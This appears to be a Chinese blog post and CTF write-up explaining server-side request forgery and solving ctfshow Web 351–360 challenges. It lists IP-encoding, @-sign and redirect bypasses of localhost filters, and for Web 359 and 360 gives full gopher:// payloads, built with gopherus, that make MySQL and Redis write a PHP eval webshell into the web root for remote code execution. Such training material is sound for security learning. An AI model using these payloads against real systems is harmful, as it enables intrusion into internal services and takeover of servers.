@@ -1,0 +1,88 @@
+{
+  "title": "SSRF及ctfshow题目",
+  "date": "2025-02-27T01:14:58+08:00",
+  "lastmod": "2025-05-07T23:44:49+08:00",
+  "draft": false,
+  "url": "/2025/02/27/ssrf及ctfshow题目/",
+  "wordpress_id": 311,
+  "wordpress_source": "https://sun1028.top/2025/02/27/ssrf%e5%8f%8actfshow%e9%a2%98%e7%9b%ae/",
+  "description": "SSRF（服务器端请求伪造） 原理简介 SSRF（Server-Side Request Forgery，服务 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h2 class="wp-block-heading">SSRF（服务器端请求伪造）</h2>
+<h3 class="wp-block-heading">原理简介</h3>
+<p class="wp-block-paragraph">SSRF（Server-Side Request Forgery，服务端请求伪造），是攻击者让服务端发起构造的指定请求链接造成的漏洞。</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/02/image-20250225233029072.png"><img alt="" class="wp-image-312" data-original="/wp-content/uploads/2025/02/image-20250225233029072.png" decoding="async" height="308" loading="lazy" sizes="auto, (max-width: 753px) 100vw, 753px" src="/wp-content/uploads/2025/02/image-20250225233029072.png" width="753"/></div></figure>
+<p class="wp-block-paragraph">由于存在防火墙的防护，导致攻击者无法直接入侵内网；</p>
+<p class="wp-block-paragraph">这时攻击者可以以服务器为跳板发起一些网络请求，从而攻击内网的应用及获取内网数据</p>
+<h2 class="wp-block-heading">SSRF形成原因</h2>
+<p class="wp-block-paragraph">SSRF(Server-Side Request Forgery:服务器端请求伪造) 是一种由攻击者构造形成由服务端发起请求的一个安全漏洞。</p>
+<p class="wp-block-paragraph">一般情况下，SSRF攻击的目标是从外网无法访问的内部系统。（正是因为它是由服务端发起的，所以它能够请求到与它相连而与外网隔离的内部系统）</p>
+<p class="wp-block-paragraph">大都是由于服务端提供了从其它服务器获取数据的功能，比如使用户从指定的URL web应用获取图片、下载文件、读取文件内容等。</p>
+<p class="wp-block-paragraph">但又没有对目标地址做严格过滤与限制，导致攻击者可以传入任意的地址来让后端服务器对其发送请求，并返回对该目标地址请求的数据</p>
+<h2 class="wp-block-heading">绕过方法</h2>
+<p class="wp-block-paragraph">对于 SSRF 绕过方法也有很多，其基础是程序有一定的防御策略，比如说验证是否为内网 ip，如果是内网 ip 则阻止其内容的读取，而判断方式如果是纯粹的验证是否为 10 开头的 ip 这种的话，则会存在很多方式的绕过。</p>
+<p class="wp-block-paragraph">首先就是 @符，对于一个 url 的访问实际上是以 @符后为准的，比如说 xxxx.com@10.10.10.10，则实际上访问的是 10.10.10.10 这个地址。</p>
+<p class="wp-block-paragraph">第二个是网址后加 xip.io，其原理是例如 10.10.10.10.xip.io 会被解析成 10.10.10.10，详细介绍可以通过 xip.io 这个网站来查看。</p>
+<p class="wp-block-paragraph">第三个就是进制转换，将 ip 转换为八进制十进制十六进制这种，同样也可以正常访问 例如将 10.10.10.10 转换为十进制是 168430090，在浏览器访问 http ://168430090 就会去访问 10.10.10.10 这个地址</p>
+<p class="wp-block-paragraph">短网址绕过</p>
+<h2 class="wp-block-heading">Web 351</h2>
+<pre class="wp-block-preformatted">​</pre>
+<pre class="wp-block-preformatted">​</pre>
+<h2 class="wp-block-heading">Web 352</h2>
+<pre class="wp-block-preformatted">&lt;?php<br/>error_reporting(0);<br/>highlight_file(__FILE__);<br/>$url=$_POST['url'];<br/>$x=parse_url($url);<br/>if($x['scheme']==='http'||$x['scheme']==='https'){<br/>if(!preg_match('/localhost|127.0.0/')){<br/>$ch=curl_init($url);<br/>curl_setopt($ch, CURLOPT_HEADER, 0);<br/>curl_setopt($ch, CURLOPT_RETURNTRANSFER, 1);<br/>$result=curl_exec($ch);<br/>curl_close($ch);<br/>echo ($result);<br/>}<br/>else{<br/>    die('hacker');<br/>}<br/>}<br/>else{<br/>    die('hacker');<br/>}<br/>?&gt; hacker</pre>
+<pre class="wp-block-preformatted">代码审计：<br/>if($x['scheme']==='http'||$x['scheme']==='https'){<br/>if(!preg_match('/localhost|127.0.0/'))<br/>从代码片段来看，其主要意图可能是对一个 URL 进行检查，确保它使用的是 http 或 https 协议，并且不指向本地地址（如 localhost 或 127.0.0.x 网段）<br/>​<br/>parse_url() 是 PHP 中的一个内置函数，用于解析一个 URL 字符串，并将其拆分为不同的组成部分，以关联数组的形式返回<br/>​<br/>解析整个 URL：调用 parse_url($url) 函数，将 URL 字符串解析为关联数组。数组的键和含义如下：<br/>scheme：URL 的协议，如 http 或 https<br/>host：URL 的主机名，如 example.com<br/>port：URL 的端口号，如 8080<br/>user：URL 中的用户名，如 username<br/>pass：URL 中的密码，如 password<br/>path：URL 的路径，如 /path/to/file.php<br/>query：URL 的查询字符串，如 param1=value1&amp;param2=value2<br/>fragment：URL 的片段标识符，如 fragment</pre>
+<pre class="wp-block-preformatted">url=http://0/flag.php<br/>url=http://0.0.0.0/flag.php<br/>url=http://0x7f.0.0.1/flag.php<br/>url=http://0177.0.0.1/flag.php</pre>
+<h2 class="wp-block-heading">Web 353</h2>
+<pre class="wp-block-preformatted">&lt;?php<br/>error_reporting(0);<br/>highlight_file(__FILE__);<br/>$url=$_POST['url'];<br/>$x=parse_url($url);<br/>if($x['scheme']==='http'||$x['scheme']==='https'){<br/>if(!preg_match('/localhost|127\.0\.|\。/i', $url)){<br/>$ch=curl_init($url);<br/>curl_setopt($ch, CURLOPT_HEADER, 0);<br/>curl_setopt($ch, CURLOPT_RETURNTRANSFER, 1);<br/>$result=curl_exec($ch);<br/>curl_close($ch);<br/>echo ($result);<br/>}<br/>else{<br/>    die('hacker');<br/>}<br/>}<br/>else{<br/>    die('hacker');<br/>}<br/>?&gt; </pre>
+<p class="wp-block-paragraph">只是多过滤了点东西</p>
+<pre class="wp-block-preformatted">127.1会被解析成127.0.0.1<br/>就是说为0可缺省<br/>在Linux中，0也会被解析为127.0.0.1<br/>127.0.0.0/8是一个本地环回地址网段，从127.0.0.1 ~ 127.255.255.254都表示localhost<br/>同时也可进制绕过</pre>
+<pre class="wp-block-preformatted">url=http://0/flag.php<br/>url=http://127.1/flag.php<br/>url=http://0x7f.0.0.1/flag.php<br/>url=http://0177.0.0.1/flag.php</pre>
+<h2 class="wp-block-heading">Web 354</h2>
+<pre class="wp-block-preformatted">&lt;?php<br/>error_reporting(0);<br/>highlight_file(__FILE__);<br/>$url=$_POST['url'];<br/>$x=parse_url($url);<br/>if($x['scheme']==='http'||$x['scheme']==='https'){<br/>if(!preg_match('/localhost|1|0|。/i', $url)){<br/>$ch=curl_init($url);<br/>curl_setopt($ch, CURLOPT_HEADER, 0);<br/>curl_setopt($ch, CURLOPT_RETURNTRANSFER, 1);<br/>$result=curl_exec($ch);<br/>curl_close($ch);<br/>echo ($result);<br/>}<br/>else{<br/>    die('hacker');<br/>}<br/>}<br/>else{<br/>    die('hacker');<br/>}<br/>?&gt; </pre>
+<pre class="wp-block-preformatted">知识点：http://sudo.cc指向127.0.0.1<br/>也可以<br/>&lt;?php header("Location: http://127.0.0.1/flag.php");<br/># POST: url=http://your-domain/ssrf.php</pre>
+<h2 class="wp-block-heading">Web 355</h2>
+<pre class="wp-block-preformatted">&lt;?php<br/>error_reporting(0);<br/>highlight_file(__FILE__);<br/>$url=$_POST['url'];<br/>$x=parse_url($url);<br/>if($x['scheme']==='http'||$x['scheme']==='https'){<br/>$host=$x['host'];<br/>if((strlen($host)&lt;=5)){<br/>$ch=curl_init($url);<br/>curl_setopt($ch, CURLOPT_HEADER, 0);<br/>curl_setopt($ch, CURLOPT_RETURNTRANSFER, 1);<br/>$result=curl_exec($ch);<br/>curl_close($ch);<br/>echo ($result);<br/>}<br/>else{<br/>    die('hacker');<br/>}<br/>}<br/>else{<br/>    die('hacker');<br/>}<br/>?&gt; </pre>
+<p class="wp-block-paragraph">对长度进行了限制，长度必须小于等于5</p>
+<p class="wp-block-paragraph">注意这是经过parse_url()分完的，对应的也就是让host这个数组长度小于5</p>
+<pre class="wp-block-preformatted">url=http://0/flag.php<br/>url=http://127.1/flag.php</pre>
+<h2 class="wp-block-heading">Web 356</h2>
+<pre class="wp-block-preformatted">&lt;?php<br/>error_reporting(0);<br/>highlight_file(__FILE__);<br/>$url=$_POST['url'];<br/>$x=parse_url($url);<br/>if($x['scheme']==='http'||$x['scheme']==='https'){<br/>$host=$x['host'];<br/>if((strlen($host)&lt;=3)){<br/>$ch=curl_init($url);<br/>curl_setopt($ch, CURLOPT_HEADER, 0);<br/>curl_setopt($ch, CURLOPT_RETURNTRANSFER, 1);<br/>$result=curl_exec($ch);<br/>curl_close($ch);<br/>echo ($result);<br/>}<br/>else{<br/>    die('hacker');<br/>}<br/>}<br/>else{<br/>    die('hacker');<br/>}<br/>?&gt; </pre>
+<p class="wp-block-paragraph">host长度限制更短了</p>
+<pre class="wp-block-preformatted">url=http://0/flag.php</pre>
+<h2 class="wp-block-heading">Web 357</h2>
+<pre class="wp-block-preformatted">&lt;?php<br/>error_reporting(0);<br/>highlight_file(__FILE__);<br/>$url=$_POST['url'];<br/>$x=parse_url($url);<br/>if($x['scheme']==='http'||$x['scheme']==='https'){<br/>$ip = gethostbyname($x['host']);<br/>echo '&lt;/br&gt;'.$ip.'&lt;/br&gt;';<br/>if(!filter_var($ip, FILTER_VALIDATE_IP, FILTER_FLAG_NO_PRIV_RANGE | FILTER_FLAG_NO_RES_RANGE)) {<br/>    die('ip!');<br/>}<br/><br/><br/>echo file_get_contents($_POST['url']);<br/>}<br/>else{<br/>    die('scheme');<br/>}<br/>?&gt;</pre>
+<p class="wp-block-paragraph">新函数：</p>
+<pre class="wp-block-preformatted">gethostbyname() 是 PHP 内置函数，其主要功能是根据给定的主机名（域名）解析出对应的 IPv4 地址。如果解析成功，会返回该主机名对应的 IPv4 地址字符串；如果解析失败，则返回原始的主机名</pre>
+<p class="wp-block-paragraph">代码审计：</p>
+<pre class="wp-block-preformatted">filter_var 是 PHP 中用于过滤和验证变量的函数，它可以对各种类型的数据进行验证和过滤操作。其基本语法为：<br/><br/>filter_var($variable, $filter, $options);<br/>$variable：需要进行过滤或验证的变量<br/>$filter：指定过滤或验证的类型，这里使用的是 FILTER_VALIDATE_IP，表示验证变量是否为有效的 IP 地址<br/>$options：可选参数，用于指定过滤或验证的额外选项<br/><br/>if(!filter_var($ip, FILTER_VALIDATE_IP, FILTER_FLAG_NO_PRIV_RANGE | FILTER_FLAG_NO_RES_RANGE)) 整体的逻辑是：<br/>如果 $ip 不是有效的 IP 地址，或者是私有 IP 地址，或者是保留 IP 地址，那么 filter_var 函数会返回 false。<br/>由于前面有取反运算符 !，所以当 filter_var 返回 false 时，条件判断为 true，会执行 if 语句块中的代码</pre>
+<p class="wp-block-paragraph">所以这边要利用重定向，利用 Location 进行重定向，写一个重定向的文件 1.php 在服务器上：</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>header("Location:http://127.0.0.1/flag.php"); </pre>
+<pre class="wp-block-preformatted">url=http://ip/1.php</pre>
+<h2 class="wp-block-heading">Web 358</h2>
+<pre class="wp-block-preformatted">&lt;?php<br/>error_reporting(0);<br/>highlight_file(__FILE__);<br/>$url=$_POST['url'];<br/>$x=parse_url($url);<br/>if(preg_match('/^http:\/\/ctf\..*show$/i',$url)){<br/>    echo file_get_contents($url);<br/>}</pre>
+<ul class="wp-block-list">
+<li><code>.*</code>：<code>.*</code> 是一个贪婪匹配模式，其中 <code>.</code> 匹配除换行符以外的任意单个字符，<code>*</code> 表示前面的元素（这里是 <code>.</code>）可以出现 0 次或多次，即匹配任意数量的任意字符。</li>
+<li><code>show</code>：直接匹配字符串 <code>show</code>。</li>
+<li><code>$</code>：匹配字符串的结束位置，意味着匹配必须在字符串的末尾结束</li>
+</ul>
+<p class="wp-block-paragraph">即以<code>http://ctf</code>开头，以show结尾</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>$url = 'http://ctf.@127.0.0.1/flag.php?show';<br/>$x = parse_url($url);<br/>var_dump($x);<br/>?&gt;<br/><br/>//运行结果:<br/>array(5) {<br/>  ["scheme"]=&gt;<br/>  string(4) "http"<br/>  ["host"]=&gt;<br/>  string(9) "127.0.0.1"<br/>  ["user"]=&gt;<br/>  string(4) "ctf."<br/>  ["path"]=&gt;<br/>  string(9) "/flag.php"<br/>  ["query"]=&gt;<br/>  string(4) "show"<br/>}<br/>其他师傅解释写的<br/>						 parse_url()  <br/>						 <br/>&lt;?php<br/>$url = 'http://username:password@hostname/path?arg=value#anchor';<br/>print_r(parse_url($url));<br/>echo parse_url($url, PHP_URL_PATH);<br/>?&gt;<br/>结果----------------------------------------------------------------------------------------------------<br/>Array<br/>(<br/>    [scheme] =&gt; http<br/>    [host] =&gt; hostname			//<br/>    [user] =&gt; username			@前<br/>    [pass] =&gt; password			@前<br/>    [path] =&gt; /path				/<br/>    [query] =&gt; arg=value		?以后的key=value<br/>    [fragment] =&gt; anchor		#以后的部分<br/>)<br/>	/path</pre>
+<h2 class="wp-block-heading">Web 359</h2>
+<p class="wp-block-paragraph">利用gopherus来进行注入</p>
+<pre class="wp-block-preformatted">username:root<br/>query:select '&lt;?php eval($_POST[1]);?&gt;' into outfile '/var/www/html/1.php'<br/>//该语句的目的是尝试将一个包含 PHP 代码&lt;?php eval($_POST[1]);?&gt;的字符串写入到服务器上/var/www/html/目录下的1.php文件中</pre>
+<p class="wp-block-paragraph">写好了去check.php传入</p>
+<pre class="wp-block-preformatted">gopher://127.0.0.1:3306/_%a3%00%00%01%85%a6%ff%01%00%00%00%01%21%00%00%00%00%00%00%00%00%00%00%00%00%00%00%00%00%00%00%00%00%00%00%00%72%6f%6f%74%00%00%6d%79%73%71%6c%5f%6e%61%74%69%76%65%5f%70%61%73%73%77%6f%72%64%00%66%03%5f%6f%73%05%4c%69%6e%75%78%0c%5f%63%6c%69%65%6e%74%5f%6e%61%6d%65%08%6c%69%62%6d%79%73%71%6c%04%5f%70%69%64%05%32%37%32%35%35%0f%5f%63%6c%69%65%6e%74%5f%76%65%72%73%69%6f%6e%06%35%2e%37%2e%32%32%09%5f%70%6c%61%74%66%6f%72%6d%06%78%38%36%5f%36%34%0c%70%72%6f%67%72%61%6d%5f%6e%61%6d%65%05%6d%79%73%71%6c%45%00%00%00%03%73%65%6c%65%63%74%20%27%3c%3f%70%68%70%20%65%76%61%6c%28%24%5f%50%4f%53%54%5b%31%5d%29%3b%3f%3e%27%20%69%6e%74%6f%20%6f%75%74%66%69%6c%65%20%27%2f%76%61%72%2f%77%77%77%2f%68%74%6d%6c%2f%31%2e%70%68%70%27%01%00%00%00%01<br/>二次URL编码<br/>gopher://127.0.0.1:3306/_%25%61%33%25%30%30%25%30%30%25%30%31%25%38%35%25%61%36%25%66%66%25%30%31%25%30%30%25%30%30%25%30%30%25%30%31%25%32%31%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%30%30%25%37%32%25%36%66%25%36%66%25%37%34%25%30%30%25%30%30%25%36%64%25%37%39%25%37%33%25%37%31%25%36%63%25%35%66%25%36%65%25%36%31%25%37%34%25%36%39%25%37%36%25%36%35%25%35%66%25%37%30%25%36%31%25%37%33%25%37%33%25%37%37%25%36%66%25%37%32%25%36%34%25%30%30%25%36%36%25%30%33%25%35%66%25%36%66%25%37%33%25%30%35%25%34%63%25%36%39%25%36%65%25%37%35%25%37%38%25%30%63%25%35%66%25%36%33%25%36%63%25%36%39%25%36%35%25%36%65%25%37%34%25%35%66%25%36%65%25%36%31%25%36%64%25%36%35%25%30%38%25%36%63%25%36%39%25%36%32%25%36%64%25%37%39%25%37%33%25%37%31%25%36%63%25%30%34%25%35%66%25%37%30%25%36%39%25%36%34%25%30%35%25%33%32%25%33%37%25%33%32%25%33%35%25%33%35%25%30%66%25%35%66%25%36%33%25%36%63%25%36%39%25%36%35%25%36%65%25%37%34%25%35%66%25%37%36%25%36%35%25%37%32%25%37%33%25%36%39%25%36%66%25%36%65%25%30%36%25%33%35%25%32%65%25%33%37%25%32%65%25%33%32%25%33%32%25%30%39%25%35%66%25%37%30%25%36%63%25%36%31%25%37%34%25%36%36%25%36%66%25%37%32%25%36%64%25%30%36%25%37%38%25%33%38%25%33%36%25%35%66%25%33%36%25%33%34%25%30%63%25%37%30%25%37%32%25%36%66%25%36%37%25%37%32%25%36%31%25%36%64%25%35%66%25%36%65%25%36%31%25%36%64%25%36%35%25%30%35%25%36%64%25%37%39%25%37%33%25%37%31%25%36%63%25%34%35%25%30%30%25%30%30%25%30%30%25%30%33%25%37%33%25%36%35%25%36%63%25%36%35%25%36%33%25%37%34%25%32%30%25%32%37%25%33%63%25%33%66%25%37%30%25%36%38%25%37%30%25%32%30%25%36%35%25%37%36%25%36%31%25%36%63%25%32%38%25%32%34%25%35%66%25%35%30%25%34%66%25%35%33%25%35%34%25%35%62%25%33%31%25%35%64%25%32%39%25%33%62%25%33%66%25%33%65%25%32%37%25%32%30%25%36%39%25%36%65%25%37%34%25%36%66%25%32%30%25%36%66%25%37%35%25%37%34%25%36%36%25%36%39%25%36%63%25%36%35%25%32%30%25%32%37%25%32%66%25%37%36%25%36%31%25%37%32%25%32%66%25%37%37%25%37%37%25%37%37%25%32%66%25%36%38%25%37%34%25%36%64%25%36%63%25%32%66%25%33%31%25%32%65%25%37%30%25%36%38%25%37%30%25%32%37%25%30%31%25%30%30%25%30%30%25%30%30%25%30%31</pre>
+<p class="wp-block-paragraph">然后访问1.php进行RCE</p>
+<h2 class="wp-block-heading">Web 360</h2>
+<p class="wp-block-paragraph">题目说是打redis</p>
+<p class="wp-block-paragraph">仍然用工具</p>
+<p class="wp-block-paragraph">这边注意redis服务器默认端口就是6379</p>
+<pre class="wp-block-preformatted">写小马<br/>gopherus --exploit redis<br/>PHPshell<br/>&lt;?php eval($_POST[1]);?&gt;</pre>
+<pre class="wp-block-preformatted">gopher://127.0.0.1:6379/_%2A1%0D%0A%248%0D%0Aflushall%0D%0A%2A3%0D%0A%243%0D%0Aset%0D%0A%241%0D%0A1%0D%0A%2428%0D%0A%0A%0A%3C%3Fphp%20eval%28%24_POST%5B1%5D%29%3B%3F%3E%0A%0A%0D%0A%2A4%0D%0A%246%0D%0Aconfig%0D%0A%243%0D%0Aset%0D%0A%243%0D%0Adir%0D%0A%2413%0D%0A/var/www/html%0D%0A%2A4%0D%0A%246%0D%0Aconfig%0D%0A%243%0D%0Aset%0D%0A%2410%0D%0Adbfilename%0D%0A%249%0D%0Ashell.php%0D%0A%2A1%0D%0A%244%0D%0Asave%0D%0A%0A<br/><br/>gopher://127.0.0.1:6379/_%25%32%41%31%25%30%44%25%30%41%25%32%34%38%25%30%44%25%30%41%66%6c%75%73%68%61%6c%6c%25%30%44%25%30%41%25%32%41%33%25%30%44%25%30%41%25%32%34%33%25%30%44%25%30%41%73%65%74%25%30%44%25%30%41%25%32%34%31%25%30%44%25%30%41%31%25%30%44%25%30%41%25%32%34%32%38%25%30%44%25%30%41%25%30%41%25%30%41%25%33%43%25%33%46%70%68%70%25%32%30%65%76%61%6c%25%32%38%25%32%34%5f%50%4f%53%54%25%35%42%31%25%35%44%25%32%39%25%33%42%25%33%46%25%33%45%25%30%41%25%30%41%25%30%44%25%30%41%25%32%41%34%25%30%44%25%30%41%25%32%34%36%25%30%44%25%30%41%63%6f%6e%66%69%67%25%30%44%25%30%41%25%32%34%33%25%30%44%25%30%41%73%65%74%25%30%44%25%30%41%25%32%34%33%25%30%44%25%30%41%64%69%72%25%30%44%25%30%41%25%32%34%31%33%25%30%44%25%30%41%2f%76%61%72%2f%77%77%77%2f%68%74%6d%6c%25%30%44%25%30%41%25%32%41%34%25%30%44%25%30%41%25%32%34%36%25%30%44%25%30%41%63%6f%6e%66%69%67%25%30%44%25%30%41%25%32%34%33%25%30%44%25%30%41%73%65%74%25%30%44%25%30%41%25%32%34%31%30%25%30%44%25%30%41%64%62%66%69%6c%65%6e%61%6d%65%25%30%44%25%30%41%25%32%34%39%25%30%44%25%30%41%73%68%65%6c%6c%2e%70%68%70%25%30%44%25%30%41%25%32%41%31%25%30%44%25%30%41%25%32%34%34%25%30%44%25%30%41%73%61%76%65%25%30%44%25%30%41%25%30%41</pre>
+<p class="wp-block-paragraph">然后访问shell.php进行RCE</p>
+
